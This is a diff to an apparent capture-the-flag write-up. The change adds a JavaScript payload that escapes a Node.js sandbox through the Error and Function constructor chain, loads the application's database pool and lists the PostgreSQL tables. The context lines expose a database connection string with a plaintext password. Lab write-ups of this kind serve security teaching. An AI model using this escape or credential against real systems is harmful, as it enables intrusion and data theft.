@@ -156,7 +156,7 @@ Its also using `pool`
 
 > A pool in Node.js is a **cache of reusable database connections** that are borrowed per request and returned afterward, avoiding the cost of opening a new connection each time
 
-# Access to the `gitea` instance
+# Reading database contents
 
 ```javascript
 const error = new Error();
@@ -197,9 +197,24 @@ DATABASE_URL=postgresql://taskflow:Pgta5kfl0w_Pr0d!@db:5432/taskflow
 
 I have found the connection string
 
-![](Pasted%20image%2020261226195919.png)
-
-So now looking on gitea i see the two users `admin` and `randy`
+```javascript
+const error = new Error()
+error.name = Symbol()
+const f = async () => error.stack
+const promise = f()
+ 
+await promise.catch(async (e) => {
+  const Error = e.constructor
+  const Function = Error.constructor
+ 
+  const getPool = new Function("return process.mainModule.require('/app/src/db.js')")
+ 
+  const pool = getPool()
+  const result = await pool.query("SELECT tablename FROM pg_tables WHERE schemaname = 'public'")
+ 
+  log(JSON.stringify(result.rows)) // make output a little nicer
+})
+```
 
 
 
